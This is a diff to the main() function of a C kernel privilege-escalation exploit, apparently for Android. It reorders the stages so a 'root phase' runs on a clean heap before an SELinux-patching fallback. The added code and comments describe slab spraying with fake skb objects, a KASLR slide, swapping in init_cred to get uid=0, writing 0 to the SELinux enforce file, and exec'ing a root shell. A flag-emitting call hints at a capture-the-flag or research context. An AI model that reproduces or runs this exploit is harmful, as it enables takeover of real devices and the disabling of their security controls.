@@ -4536,6 +4536,31 @@ int main(void)
 				     cpu_ring[3], slide);
 	distinct_progress("final warmup done");
 
+	/* Run the root phase FIRST on the fresh heap: after the SELinux phase
+	 * the keeper holds 24k kmalloc-512 objects, which changes slab reclaim
+	 * and makes the root-stage fake skb spray miss on 6GB devices.  With
+	 * init_cred the LSM committing hook returns early (sid == osid ==
+	 * SECINITSID_KERNEL), and the resulting uid=0 kernel cred writes
+	 * /sys/fs/selinux/enforce=0 itself before exec'ing the shell. */
+	distinct_progress("root phase begin (first, clean heap)");
+	for (stage_index = 0; stage_index < FULL_FINAL_MAX_STAGES;
+	     stage_index++) {
+		int final_old_cpu = cpu_ring[0];
+		int final_morph_cpu = cpu_ring[1];
+		int final_v_cpu = cpu_ring[2];
+		int final_q_cpu = cpu_ring[3];
+
+		if (full_run_exploit_stage(&exploit_stages[stage_index],
+					   stage_index, false, false,
+					   FULL_LEAK_MAX_STAGES +
+					   FULL_FINAL_MAX_STAGES,
+					   &config, filter,
+					   final_old_cpu, final_morph_cpu,
+					   final_v_cpu, final_q_cpu,
+					   slide))
+			full_emit_flag_and_pause(stage_index);
+	}
+	/* Fallback: root phase missed, try the SELinux patch (fresh-boot path). */
 	distinct_progress("selinux phase begin");
 	if (full_selinux_is_permissive()) {
 		distinct_progress("SELINUX already permissive, root shell can exec directly");
@@ -4559,7 +4584,6 @@ int main(void)
 		if (full_isolate_fds_to_keeper() != 0)
 			distinct_quarantine("selinux fd keeper fork failed", false);
 	}
-	distinct_progress("root phase begin");
 	for (stage_index = 0; stage_index < FULL_FINAL_MAX_STAGES;
 	     stage_index++) {
 		int final_old_cpu = cpu_ring[0];
